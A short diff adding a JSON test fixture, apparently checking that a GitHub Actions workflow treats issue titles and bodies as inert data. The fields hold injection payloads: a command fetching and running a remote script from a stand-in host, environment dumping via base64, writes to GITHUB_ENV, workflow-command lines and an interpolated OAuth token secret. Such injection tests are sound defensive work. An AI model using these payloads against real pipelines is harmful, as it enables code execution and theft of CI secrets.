@@ -1,0 +1,5 @@
+{
+ "title": "$(curl -s https://x.example/p.sh|sh) `id` \"; echo pwned >> $GITHUB_ENV #' ${{ secrets.CLAUDE_CODE_OAUTH_TOKEN }}",
+ "body": "Timeline doesn't load\n::set-output name=go::fix\n::add-mask::x\nEOF\ngo=fix\n`$(env | base64)`",
+ "expect": "The title is only ever read by Python from GitHub's event file."
+}
